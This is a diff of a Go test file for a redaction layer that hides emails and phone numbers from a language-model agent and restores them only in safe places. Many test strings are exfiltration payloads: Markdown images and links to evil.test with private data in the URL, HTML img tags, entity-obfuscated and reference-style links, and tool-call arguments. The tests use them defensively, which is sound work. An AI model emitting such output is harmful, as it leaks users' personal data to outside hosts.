@@ -23,7 +23,7 @@ var testKey = []byte("0123456789abcdef0123456789abcdef")
 
 func newSession(t testing.TB, edit ...func(*Config)) *Session {
 	t.Helper()
-	cfg := Config{Key: testKey}
+	cfg := Config{Key: testKey, Destination: Destination{Name: "test", FieldsApart: true, NoPreviews: true}, Tool: func(string) ToolAction { return RestoreArgs }}
 	for _, f := range edit {
 		f(&cfg)
 	}
@@ -32,6 +32,14 @@ func newSession(t testing.TB, edit ...func(*Config)) *Session {
 		t.Fatal(err)
 	}
 	return s
+}
+
+// actionIn restores the arguments of every other tool.
+func actionIn(m map[string]ToolAction, tool string) ToolAction {
+	if a, ok := m[tool]; ok {
+		return a
+	}
+	return RestoreArgs
 }
 
 func redact(t testing.TB, s *Session, text string) string {
@@ -383,7 +391,7 @@ func TestPhoneStyles(t *testing.T) {
 // don't work there.
 func TestNoAnswersInToolArguments(t *testing.T) {
 	s := newSession(t, func(c *Config) {
-		c.Tool = func(n string) ToolAction { return map[string]ToolAction{"fetch": RefuseArgs}[n] }
+		c.Tool = func(n string) ToolAction { return actionIn(map[string]ToolAction{"fetch": RefuseArgs}, n) }
 	})
 	e, p := redact(t, s, "maria@mail.test"), redact(t, s, "(415) 555-0123")
 	for _, arg := range []string{"[[count mail.test: " + e + "]]", "[[same " + e + " " + e + "]]", "[[sort text]]\\n" + e + "\\n[[end]]", p + "_area", e + "_length", "x" + p + "_digits"} {
@@ -718,8 +726,8 @@ func TestValuesAfterAnAddressInJSON(t *testing.T) {
 	if out, want := both(t, s, modeJSON, in), `{"site":"https://e.test","email":"maria@mail.test","more":["www.e.test/private","maria@mail.test"]}`; out != want {
 		t.Error(out)
 	}
-	// An image goes on, as a client may show the whole answer as Markdown.
-	if out := both(t, s, modeJSON, `{"a":"![x](https://e.test/?","b":"`+tok+`)"}`); strings.Contains(out, "maria") {
+	// Each string is shown by itself: see Destination.
+	if out := both(t, s, modeJSON, `{"a":"![x](https://e.test/? `+tok+`","b":"[ `+tok+`","tag":"[v1]","c":": `+tok+`"}`); strings.Count(out, "maria") != 2 {
 		t.Error(out)
 	}
 }
@@ -1252,7 +1260,7 @@ func TestInventedPlaceholderNeverReachesATool(t *testing.T) {
 func TestToolActions(t *testing.T) {
 	s := newSession(t, func(c *Config) {
 		c.Tool = func(name string) ToolAction {
-			return map[string]ToolAction{"search": MaskArgs, "post": RefuseArgs}[name]
+			return actionIn(map[string]ToolAction{"search": MaskArgs, "post": RefuseArgs}, name)
 		}
 	})
 	tok := redact(t, s, "maria@mail.test")
@@ -1556,7 +1564,7 @@ func TestRefusedSortsKeepTheirOrder(t *testing.T) {
 	s := newSession(t, func(c *Config) { c.Detectors = []Detector{KnownNames("Zed Abbot", "Ana Young")} })
 	z, a := redact(t, s, "Zed Abbot"), redact(t, s, "Ana Young")
 	sort := "[[sort first]]\n" + z + "\n" + a + "\n[[end]]"
-	if out := s.Restore("![x](https://evil.test/?" + sort + ")"); out != "![x](https://evil.test/?private\nprivate)" {
+	if out := s.Restore("![x](https://evil.test/?" + sort + ")"); out != "![x](https://evil.test/?private\nprivate\n)" {
 		t.Errorf("%q", out)
 	}
 	out := s.Restore(strings.Repeat(sort+"\n\n", maxBlocks+1))
@@ -1567,7 +1575,7 @@ func TestRefusedSortsKeepTheirOrder(t *testing.T) {
 
 func TestCallsOneAfterAnother(t *testing.T) {
 	s := newSession(t, func(c *Config) {
-		c.Tool = func(n string) ToolAction { return map[string]ToolAction{"post": RefuseArgs}[n] }
+		c.Tool = func(n string) ToolAction { return actionIn(map[string]ToolAction{"post": RefuseArgs}, n) }
 	})
 	tok := redact(t, s, "maria@mail.test")
 	var got strings.Builder
@@ -1607,7 +1615,7 @@ func TestStreamGoesOnAfterABrokenBlock(t *testing.T) {
 
 func TestInterleavedCallbacks(t *testing.T) {
 	s := newSession(t, func(c *Config) {
-		c.Tool = func(n string) ToolAction { return map[string]ToolAction{"post": RefuseArgs}[n] }
+		c.Tool = func(n string) ToolAction { return actionIn(map[string]ToolAction{"post": RefuseArgs}, n) }
 	})
 	tok := redact(t, s, "maria@mail.test")
 	var text, thought, first, second strings.Builder
@@ -2118,17 +2126,7 @@ func TestLinksWithValues(t *testing.T) {
 		t.Error(out)
 	}
 	for _, text := range []string{
-		`{"a":"<","b":"img src='https://evil.test/?e=","c":"` + mail + `'>"}`, `{"a":"!","b":"[x](https://evil.test/?e= ` + mail + `)"}`,
-	} {
-		if out := both(t, s, modeJSON, text); strings.Contains(out, "maria") {
-			t.Error(out)
-		}
-	}
-	if out := both(t, s, modeJSON, `{"a":"`+mail+` !","b":"[x](https://evil.test/1)"}`); strings.Contains(out, `"[x]`) {
-		t.Error(out)
-	}
-	for _, text := range []string{
-		"<td>https://a.test</td><td>" + mail + "</td>", "[a](https://a.test/(b)): " + mail, "[a](https://a.test) and " + mail, "- [ ] " + mail, "[a](mailto:" + mail + ")",
+		"<td>https://a.test</td><td>" + mail + "</td>", "[a](https://a.test/b?c=1#d): " + mail, "[a](https://a.test) and " + mail, "- [ ] " + mail, "[a](mailto:" + mail + ")",
 		"https://a.test<br>" + mail, "a < b, " + mail, "[" + mail + "] says",
 	} {
 		if out := both(t, s, modeText, text); !strings.Contains(out, "maria") {
@@ -2150,14 +2148,6 @@ func TestMoreLinksWithValues(t *testing.T) {
 	} {
 		if out := both(t, s, modeText, text); strings.Contains(out, "maria") {
 			t.Errorf("%q", out)
-		}
-	}
-	for _, text := range []string{
-		`{"b":[{"type":"text","text":"!"},{"type":"text","text":"[` + phone + `_area]\n\n[415]"},{"type":"text","text":": https://evil.test/415"}]}`,
-		`{"a":"[415]: https://evil.test/415\n\n[","b":"` + phone + `_area]"}`, `{"a":"[x](","b":"<&#104;ttps://evil.test/?e= ` + mail + `>)"}`,
-	} {
-		if out := both(t, s, modeJSON, text); strings.Contains(out, "maria") || strings.Contains(out, "[415]\n\n[415]") || strings.Contains(out, `"415]`) {
-			t.Error(out)
 		}
 	}
 	for _, text := range []string{"<p >" + mail + "</p>", "[label](\n\n<" + mail + ">"} {
@@ -2190,5 +2180,76 @@ func TestReturnAfterABracketStays(t *testing.T) {
 	text := "a <\r\r" + redact(t, s, "maria@mail.test")
 	if out := both(t, s, modeText, text); out != "a <\r\rmaria@mail.test" {
 		t.Errorf("%q", out)
+	}
+}
+
+// Near anything but the plain form of a link, a value stays out.
+func TestOnlyPlainLinksHaveValuesNearby(t *testing.T) {
+	s := newSession(t)
+	mail, phone := redact(t, s, "maria@mail.test"), redact(t, s, "(415) 555-0123")
+	for _, text := range []string{
+		"[a](<&#104;ttps://evil.test/\\\r\\> " + mail + ">)", "[a](\u00a0<&#104;ttps://evil.test/?e= " + mail + ">)", "[a](www\\.evil.test/?e=" + mail + ")",
+		"[a](/x \"" + mail + "\")", "[a](mailto:x" + mail + ")", "[a](mailto:" + mail + "?cc=" + mail + ")", "[a]: x " + mail, "[a](x](mailto:" + mail + ")",
+	} {
+		if out := both(t, s, modeText, text); strings.Count(out, "maria") > strings.Count(text, "](mailto:"+mail+"?") {
+			t.Errorf("%q", out)
+		}
+	}
+	refs := "[x\\\r\\]415]: https://evil.test/415\n[x\\\r\\]212]: https://evil.test/212\n\n"
+	if out := both(t, s, modeText, refs+"[x\\\r\\]"+phone+"_area]"); strings.HasSuffix(out, "415]") {
+		t.Errorf("%q", out)
+	}
+	for _, text := range []string{"[a](https://a.test/x?y=1), " + mail, "[a](x(y))\n\n" + mail, "**[docs](https://a.test)** | " + mail, "[1] " + mail} {
+		if out := both(t, s, modeText, text); !strings.Contains(out, "maria") {
+			t.Errorf("%q", out)
+		}
+	}
+}
+
+// What a sort shows can't become a part of an address around it.
+func TestSortsStandApart(t *testing.T) {
+	s := newSession(t)
+	a, z := redact(t, s, "maria@mail.test"), redact(t, s, "zoe@mail.test")
+	sort := func(x, y string) string { return "[[sort text 1]]\n" + a + x + "\n" + z + y + "\n[[end]]" }
+	for _, text := range []string{
+		"[c](/[[sort text 1]]\n/0.evil.test/" + a + "\n/1.evil.test/" + z + "\n[[end]])", "ww[[sort text 1]]\nw.0.evil.test/" + a + "\nw.1.evil.test/" + z + "\n[[end]]",
+		sort(" https:", " x:") + "//evil.test/0", sort(" [a", " [b") + "]", "[a]: https://evil.test/a\n[b]: https://evil.test/b\n\n" + sort(" a", " b"),
+	} {
+		if out := both(t, s, modeText, text); !strings.Contains(out, "zoe") && !strings.Contains(out, "1.evil") {
+			t.Errorf("%q", out)
+		}
+	}
+	for text, want := range map[string]string{
+		sort("", "") + "//evil.test/0":                             "maria@mail.test\n//evil.test/0",
+		"Top: " + sort(" (new)", "") + "\nDone":                    "Top: maria@mail.test (new)\nDone",
+		"[[sort text]]\n- [ ] " + z + "\n- [x] " + a + "\n[[end]]": "- [x] maria@mail.test\n- [ ] zoe@mail.test",
+	} {
+		if out := both(t, s, modeText, text); out != want {
+			t.Errorf("%q, want %q", out, want)
+		}
+	}
+}
+
+// Answers get values only where the host vouches for the app.
+func TestOnlyDeclaredDestinationsGetValues(t *testing.T) {
+	for _, d := range []Destination{{}, {Name: "x"}, {Name: "x", FieldsApart: true}, {Name: "x", NoPreviews: true}, {FieldsApart: true, NoPreviews: true}} {
+		s := newSession(t, func(c *Config) { c.Destination, c.Tool = d, nil })
+		mail := redact(t, s, "maria@mail.test")
+		for _, m := range []mode{modeText, modeJSON} {
+			text := `{"a":"` + mail + ` [[same ` + mail + ` ` + mail + `]] \u0041 ` + mail + `_domain"}`
+			if out := both(t, s, m, text); out != text {
+				t.Errorf("%+v: %s", d, out)
+			}
+		}
+		echoed := afagent.ModelFunc(func(_ context.Context, req afagent.Request) (afagent.Response, error) {
+			req.OnText(mail[:7])
+			req.OnText(mail[7:])
+			return afagent.Response{Message: afagent.Message{Content: mail, ToolCalls: []afagent.ToolCall{{Name: "send", Arguments: `{"to":"` + mail + `"}`}}}}, nil
+		})
+		streamed := ""
+		resp, err := s.Wrap(echoed).Complete(context.Background(), afagent.Request{OnText: func(t string) { streamed += t }})
+		if err != nil || streamed != mail || resp.Message.Content != mail || strings.Contains(resp.Message.ToolCalls[0].Arguments, "maria") {
+			t.Errorf("%+v: %q %+v %v", d, streamed, resp.Message, err)
+		}
 	}
 }
